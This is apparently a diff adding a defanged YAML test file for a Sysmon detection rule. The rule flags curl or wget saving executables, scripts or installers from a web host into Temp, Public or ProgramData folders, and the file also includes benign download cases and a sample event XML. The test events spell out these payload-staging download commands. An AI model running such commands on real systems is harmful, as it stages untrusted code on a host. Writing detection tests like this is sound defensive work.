@@ -1,0 +1,42 @@
+# SPDX-License-Identifier: LicenseRef-PolyForm-Strict-1.0.0
+# Copyright (c) 2026 Utsha Basak
+# Defanged: documentation domains and made-up files.
+rule: PRH-EXEC-005
+start: 2026-10-24T09:00:00Z
+defaults:
+  log_source: sysmon
+  event.category: process
+  event.action: process.created
+  process.name: curl.exe
+  host: ws01.corp.example
+cases:
+  - name: a program saved in the Temp folder alerts and names the process
+    expect: {alerts: 1, entities: [{process.pid: '4242', process.name: curl.exe}]}
+    events:
+      - {process.pid: 4242, process.command_line: 'curl -o C:\Users\me\AppData\Local\Temp\viewer.exe https://www.example.com/viewer.exe'}
+
+  - name: other ways to write the same alert
+    expect: {alerts: 4}
+    events:
+      - {process.command_line: 'curl.exe -sLo "C:\Users\Public\my viewer.msi" https://www.example.com/v'}
+      - {process.command_line: 'curl https://www.example.com/v --output C:/ProgramData/v.dll'}
+      - {process.command_line: 'curl https://www.example.com/v -o %TEMP%\v.ps1 --silent'}
+      - {process.name: wget.exe, process.command_line: 'wget --output-document=C:\Temp\v.bat https://www.example.com/v'}
+
+  - name: ordinary downloads do not alert
+    expect: {alerts: 0}
+    events:
+      - {process.command_line: 'curl https://www.example.com/'}
+      - {process.command_line: 'curl -o data.json https://www.example.com/data.json'}
+      - {process.command_line: 'curl -o C:\Users\me\AppData\Local\Temp\page.html https://www.example.com/'}
+      - {process.command_line: 'curl -L -o C:\src\tools\uv.exe https://www.example.com/uv.exe'}
+      - {process.command_line: 'curl -fsS -o /dev/null -w "%{http_code}" https://www.example.com/setup.exe'}
+      - {process.command_line: 'curl -X POST https://www.example.com/tmp/run.exe'}
+      - {process.name: git.exe, process.command_line: 'git clone https://www.example.com/x.git C:\Temp\x'}
+
+  - name: Sysmon event XML
+    expect: {alerts: 1}
+    log:
+      parser: windows_security
+      lines:
+        - '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Sysmon"/><EventID>1</EventID><TimeCreated SystemTime="2026-10-24T09:00:00.0000000Z"/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>WS01.corp.example</Computer></System><EventData><Data Name="UtcTime">2026-10-24 09:00:00.000</Data><Data Name="ProcessId">4242</Data><Data Name="Image">C:\Windows\System32\curl.exe</Data><Data Name="CommandLine">curl -o C:\Users\me\AppData\Local\Temp\viewer.exe https://www.example.com/viewer.exe</Data><Data Name="User">CORP\amina</Data><Data Name="ParentProcessId">4100</Data><Data Name="ParentImage">C:\Windows\explorer.exe</Data></EventData></Event>'
